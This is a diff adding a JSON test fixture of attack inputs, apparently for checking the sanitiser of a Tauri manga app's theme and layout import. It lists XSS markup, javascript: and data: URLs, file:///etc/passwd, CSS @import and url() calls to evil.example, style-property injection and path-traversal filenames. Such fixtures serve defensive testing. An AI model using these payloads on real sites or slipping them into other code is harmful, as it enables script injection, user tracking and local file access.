@@ -1,0 +1,62 @@
+{
+  "description": "Security attack vector suite covering R4 XSS, unsafe URLs, CSS injection, banner.position injection, invalid JSON/layouts, and path traversal filenames.",
+  "markdownXss": [
+    "<script>window.__xss=1;alert(1)</script>",
+    "<img src=\"x\" onerror=\"window.__xss=2\">",
+    "<svg onload=\"window.__xss=3\"><script>alert(1)</script></svg>",
+    "<iframe src=\"https://evil.example/embed\"></iframe>",
+    "<a href=\"javascript:window.__xss=4\">click</a>",
+    "[click me](javascript:alert(1))",
+    "[vb](vbscript:msgbox(1))",
+    "[data](data:text/html,<script>alert(1)</script>)",
+    "[insecure](http://insecure.example.com/phish)",
+    "<div style=\"position:fixed;inset:0;background:url(javascript:alert(1))\" onclick=\"alert(1)\">spoof</div>",
+    "**bold** <span onmouseover=\"window.__xss=5\">hover</span>"
+  ],
+  "urlSchemes": [
+    "http://example.com/avatar.png",
+    "javascript:alert(1)",
+    "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+    "data:image/svg+xml,<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(1)\"/>",
+    "vbscript:msgbox(1)",
+    "file:///etc/passwd",
+    "\\\\attacker-share\\payload.png"
+  ],
+  "cssInjection": [
+    "@import url(\"https://evil.example/steal.css\");",
+    "@import \"http://evil.example/x.css\";",
+    ".x { background: url(\"http://evil.example/track.png\"); }",
+    ".x { background-image: url(javascript:alert(1)); }",
+    ".x { width: expression(alert(1)); }",
+    ".x { -moz-binding: url(\"https://evil.example/xbl.xml#xss\"); }",
+    ".x { behavior: url(xss.htc); }",
+    "/* comment */ .x { background: u\\72l(http://evil.example/bypass.png); }",
+    "body, #root, .mangaba-sidebar { display: none !important; }"
+  ],
+  "bannerPositionInjection": [
+    "center; background-image: url(http://evil.example/x.png)",
+    "50% 50%; expression(alert(1))",
+    "center url(javascript:alert(1))"
+  ],
+  "invalidImportJson": [
+    "{bad json",
+    {
+      "schemaVersion": 2,
+      "theme": { "accent": "red", "mode": "sepia", "radius": "xl", "font": "comic-sans", "background": { "type": "video", "overlay": 2.5, "blur": 999 } },
+      "blocks": [{ "id": "x", "type": "html", "html": "<script>window.__xss=99</script>" }]
+    },
+    {
+      "schemaVersion": 2,
+      "blocks": [{ "id": "bad-grid", "type": "mangaGrid", "visible": true, "source": "watching", "limit": 99, "columns": 12 }]
+    }
+  ],
+  "pathTraversalFilenames": [
+    "../../src-tauri/tauri.conf.json",
+    "../evil.css",
+    "sub/dir/theme.css",
+    "..\\..\\windows.css",
+    "theme.css\u0000.txt",
+    "malicious.js"
+  ],
+  "forbiddenBlockTypes": ["html", "script", "iframe", "animeStats"]
+}
